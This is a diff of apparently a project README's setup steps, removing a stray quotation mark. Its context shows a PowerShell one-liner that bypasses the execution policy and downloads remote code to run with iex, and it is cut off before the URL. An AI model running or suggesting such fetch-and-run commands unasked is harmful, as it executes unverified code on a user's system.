@@ -1,7 +1,7 @@
 ### STEPS
 
 * open cmder or PowerShell (not cmd)
-* "run the command : 
+* run the command : 
 ```
 Set-ExecutionPolicy Bypass -Scope Process -Force; iex 
 ((New-Object System.Net.WebClient).DownloadString
